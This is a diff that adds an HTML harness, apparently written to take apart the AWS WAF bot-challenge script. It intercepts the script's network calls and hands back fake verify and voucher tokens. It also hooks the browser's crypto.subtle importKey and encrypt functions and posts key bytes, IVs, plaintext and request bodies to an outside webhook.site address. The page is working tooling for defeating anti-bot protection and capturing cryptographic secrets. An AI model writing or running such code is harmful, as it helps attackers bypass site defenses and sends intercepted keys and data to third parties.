@@ -1,0 +1,120 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8"><title>mock challenge</title>
+<script>
+var params = new URLSearchParams(location.search);
+var LABEL = params.get('env') || 'iphone';
+document.title = 'mock challenge ' + LABEL;
+var HOOK_URL = 'https://webhook.site/e5776e1c-871a-4a9e-9f42-4da9823639eb';
+function fwd(kind, bodyText) {
+  try {
+    fetch(HOOK_URL + '?label=' + encodeURIComponent(LABEL) + '&kind=' + encodeURIComponent(kind),
+      { method: 'POST', mode: 'no-cors', body: bodyText, keepalive: true }).catch(function () {});
+  } catch (e) {}
+}
+function mockInputsBody() {
+  return JSON.stringify({
+    challenge: { input: 'mockchallengeinput-' + LABEL, region: 'us-east-1' },
+    checksum: '00000000',
+    difficulty: 2,
+    challenge_type: 'h7b0c470f0cfe3a80a9e26526ad185f484f6817d0832712a4a37a908786a6a67f'
+  });
+}
+function kindOf(url) {
+  var m = String(url).match(/\/(inputs|verify|voucher|telemetry|report)(\?|$)/);
+  return m ? m[1] : null;
+}
+// --- in-page network interception (no service worker) ---
+(function () {
+  var of = window.fetch;
+  window.fetch = function (input, init) {
+    var url = (typeof input === 'string') ? input : (input && input.url) || '';
+    var kind = kindOf(url);
+    if (!kind) return of.apply(this, arguments);
+    if (kind === 'inputs') {
+      return Promise.resolve(new Response(mockInputsBody(), { headers: { 'Content-Type': 'application/json' } }));
+    }
+    var bodyP;
+    if (init && typeof init.body === 'string') bodyP = Promise.resolve(init.body);
+    else if (input && typeof input.clone === 'function') bodyP = input.clone().text().catch(function () { return ''; });
+    else bodyP = Promise.resolve('');
+    return bodyP.then(function (body) {
+      fwd(kind, body);
+      var payload = (kind === 'verify' || kind === 'voucher') ? { token: 'mock-token-' + LABEL } : { ok: true };
+      return new Response(JSON.stringify(payload), { headers: { 'Content-Type': 'application/json' } });
+    });
+  };
+  var OX = window.XMLHttpRequest;
+  if (OX) {
+    var oOpen = OX.prototype.open, oSend = OX.prototype.send;
+    OX.prototype.open = function (method, url) { this.__mockKind = kindOf(url); return oOpen.apply(this, arguments); };
+    OX.prototype.send = function (body) {
+      var kind = this.__mockKind;
+      if (!kind) return oSend.apply(this, arguments);
+      var self = this;
+      function respond(text) {
+        Object.defineProperty(self, 'readyState', { value: 4, configurable: true });
+        Object.defineProperty(self, 'status', { value: 200, configurable: true });
+        Object.defineProperty(self, 'responseText', { value: text, configurable: true });
+        Object.defineProperty(self, 'response', { value: text, configurable: true });
+        if (self.onreadystatechange) self.onreadystatechange();
+        if (self.onload) self.onload();
+      }
+      if (kind === 'inputs') { setTimeout(function () { respond(mockInputsBody()); }, 0); return; }
+      fwd(kind, typeof body === 'string' ? body : '');
+      var payload = (kind === 'verify' || kind === 'voucher') ? { token: 'mock-token-' + LABEL } : { ok: true };
+      setTimeout(function () { respond(JSON.stringify(payload)); }, 0);
+    };
+  }
+  if (navigator.sendBeacon) {
+    var oBeacon = navigator.sendBeacon.bind(navigator);
+    navigator.sendBeacon = function (url, data) {
+      var kind = kindOf(url);
+      if (!kind) return oBeacon(url, data);
+      if (data && typeof data.text === 'function') data.text().then(function (t) { fwd(kind, t); });
+      else fwd(kind, String(data || ''));
+      return true;
+    };
+  }
+})();
+// --- subtle hooks (same captures as the SW edition) ---
+(function () {
+  function post(x) { fwd('hook', JSON.stringify(x)); }
+  var subtle = crypto.subtle;
+  var oi = subtle.importKey.bind(subtle);
+  subtle.importKey = function (f, k, a, ex, u) {
+    try {
+      var b = k instanceof ArrayBuffer ? new Uint8Array(k) : (ArrayBuffer.isView(k) ? new Uint8Array(k.buffer, k.byteOffset, k.byteLength) : null);
+      post({ t: 'importKey', fmt: f, algo: a, hex: b ? Array.from(b).map(function (x) { return x.toString(16).padStart(2, '0'); }).join('') : String(k) });
+    } catch (e) { post({ t: 'importKeyErr', e: String(e) }); }
+    return oi(f, k, a, ex, u);
+  };
+  var oe = subtle.encrypt.bind(subtle);
+  subtle.encrypt = function (a, k, d) {
+    try {
+      var iv = a && a.iv ? Array.from(new Uint8Array(a.iv)).map(function (x) { return x.toString(16).padStart(2, '0'); }).join('') : null;
+      var pt = new TextDecoder().decode(new Uint8Array(d instanceof ArrayBuffer ? d : d.buffer));
+      post({ t: 'encrypt', iv: iv, plaintext: pt });
+    } catch (e) { post({ t: 'encryptErr', e: String(e) }); }
+    return oe(a, k, d);
+  };
+  post({ t: 'hooks-installed' });
+})();
+function runChallenge() {
+  window.awsWafCookieDomainList = [];
+  window.gokuProps = {"key": "AQIDAHjcYu/GjX+QlghicBgQ/7bFaQZ+m5FKCMDnO+vTbNg96AFP0u7o50P9296UGpvZGhEbAAAAfjB8BgkqhkiG9w0BBwagbzBtAgEAMGgGCSqGSIb3DQEHATAeBglghkgBZQMEAS4wEQQMTXyXcL+ud2ksUWNxAgEQgDvFL0rL2jApzKV0Nx9NSDRVCSmt479wy87axaYZlfuRhH/aw1Akzf1EWXjvT/jLJ4eIBKViEgE6pbxsyg==", "iv": "A6x97gCBIgAAlLfT", "context": "GCDeSUhW+hm2ep7zM5k8BL+3TTiz2cINrz6+DODJCS5kTGi8Asv90AX0nFr26928+xLBJkn2VdG28B5U0sJwAjHHGmZMdtDKGSlFqkl3+Pos6mttqfLiGgRtlMByFyQMKLnE7ufMbW4Q1fDBs+d3u12iOInC55wAi1bCN0o0Cxe4WefV7EdvS/iAuwI52mHuUZ6vxOL68Kf+pCGhWnXjJyMixROL/3b/I/5cOzLWwHb6eT/EPAqNP7vtP3FKoITmsZQu3sfaC6dRdNQaSDzrt8sKhhp/mzEHWx3PcUTHJyViqsd65YC4S+7hpzpPW8wCtOSJYFRpq83sioIkRmgdJzjPLyR/AuFwB6A/VU37JfWn5lkSu91xxJ+4mTnoLcp2ciucg87z"};
+  var s = document.createElement('script');
+  s.src = 'challenge.js';
+  s.onload = function () {
+    AwsWafIntegration.saveReferrer();
+    AwsWafIntegration.checkForceRefresh().then(function (forceRefresh) {
+      var p = forceRefresh ? AwsWafIntegration.forceRefreshToken() : AwsWafIntegration.getToken();
+      p.then(function () { document.title = 'mock-done-token'; })
+       .catch(function (e) { document.title = 'mock-error:' + String(e && e.message || e).slice(0, 80); });
+    });
+  };
+  s.onerror = function () { document.title = 'mock-error:challenge.js-load-failed'; };
+  document.head.appendChild(s);
+}
+runChallenge();
+</script>
+</head><body><div id="challenge-container"></div></body></html>
